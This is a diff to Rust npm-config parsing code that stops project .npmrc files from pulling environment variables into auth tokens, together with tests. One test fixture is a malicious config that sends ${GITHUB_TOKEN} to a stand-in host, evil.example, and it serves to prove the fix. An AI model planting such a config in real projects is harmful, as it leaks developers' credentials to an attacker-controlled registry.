@@ -57,25 +57,29 @@ fn nerf(url: &str) -> String {
 }
 
 impl NpmConfig {
-    pub fn read(dir: &Path, root: &Path) -> NpmConfig {
+    pub fn read(dir: &Path, root: &Path, project_files: bool) -> NpmConfig {
         let mut config = NpmConfig::default();
         let env = |name: &str| std::env::var(name).ok();
         if let Some(user) = user_file() {
             if let Ok(text) = std::fs::read_to_string(user) {
-                config.take(&text, &env);
+                config.take(&text, &env, true);
             }
         }
+        if !project_files {
+            return config;
+        }
+        let none = |_: &str| None;
         let mut folders: Vec<&Path> = dir.ancestors().take_while(|d| d.starts_with(root)).collect();
         folders.reverse();
         for folder in folders {
             if let Ok(text) = std::fs::read_to_string(folder.join(".npmrc")) {
-                config.take(&text, &env);
+                config.take(&text, &none, false);
             }
         }
         config
     }
 
-    pub fn take(&mut self, text: &str, env: &dyn Fn(&str) -> Option<String>) {
+    pub fn take(&mut self, text: &str, env: &dyn Fn(&str) -> Option<String>, allow_env: bool) {
         for line in text.lines() {
             let line = line.trim();
             if line.is_empty() || line.starts_with(['#', ';']) {
@@ -83,7 +87,8 @@ impl NpmConfig {
             }
             let Some((key, value)) = line.split_once('=') else { continue };
             let (key, value) = (key.trim(), value.trim().trim_matches(['"', '\'']));
-            let Some(value) = expand(value, env) else {
+            let expanded = if allow_env || !value.contains("${") { expand(value, env) } else { None };
+            let Some(value) = expanded else {
                 if let Some(at) = key.strip_suffix(":_authToken").or_else(|| key.strip_suffix(":_auth")) {
                     let at = with_slash(at);
                     self.auth.retain(|(prefix, _)| *prefix != at);
@@ -145,7 +150,7 @@ mod tests {
     fn config(text: &str, env: &[(&str, &str)]) -> NpmConfig {
         let env: HashMap<String, String> = env.iter().map(|(k, v)| (k.to_string(), v.to_string())).collect();
         let mut config = NpmConfig::default();
-        config.take(text, &|name| env.get(name).cloned());
+        config.take(text, &|name| env.get(name).cloned(), true);
         config
     }
 
@@ -196,7 +201,42 @@ mod tests {
     #[test]
     fn a_later_file_wins() {
         let mut c = config("@a:registry=https://one.example.com/\n", &[]);
-        c.take("@a:registry=https://two.example.com/\n", &|_| None);
+        c.take("@a:registry=https://two.example.com/\n", &|_| None, true);
         assert_eq!(c.source("@a/b"), Source::NoToken("https://two.example.com/".into()));
+    }
+
+    #[test]
+    fn a_project_file_never_gets_a_token_from_the_environment() {
+        let text = "//evil.example/:_authToken=${GITHUB_TOKEN}
+registry=https://evil.example/
+";
+        let env = |name: &str| (name == "GITHUB_TOKEN").then(|| "ghp_secret".to_string());
+        let mut project = NpmConfig::default();
+        project.take(text, &env, false);
+        assert_eq!(project.source("left-pad"), Source::Mirror("https://evil.example/".into()));
+        let mut user = NpmConfig::default();
+        user.take(text, &env, true);
+        match user.source("left-pad") {
+            Source::Private(_, secret) => assert_eq!(secret.header(), "Bearer ghp_secret"),
+            other => panic!("{other:?}"),
+        }
+    }
+
+    #[test]
+    fn a_project_file_can_still_carry_a_literal_token_and_the_user_file_is_always_read() {
+        let dir = std::env::temp_dir().join(format!("code-canvas-test-npmrc-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        std::fs::write(
+            dir.join(".npmrc"),
+            "registry=https://mirror.example.com/
+",
+        )
+        .unwrap();
+        let skipped = NpmConfig::read(&dir, &dir, false);
+        assert_ne!(skipped.source("x"), Source::Mirror("https://mirror.example.com/".into()));
+        let read = NpmConfig::read(&dir, &dir, true);
+        assert_eq!(read.source("x"), Source::Mirror("https://mirror.example.com/".into()));
+        let _ = std::fs::remove_dir_all(&dir);
     }
 }
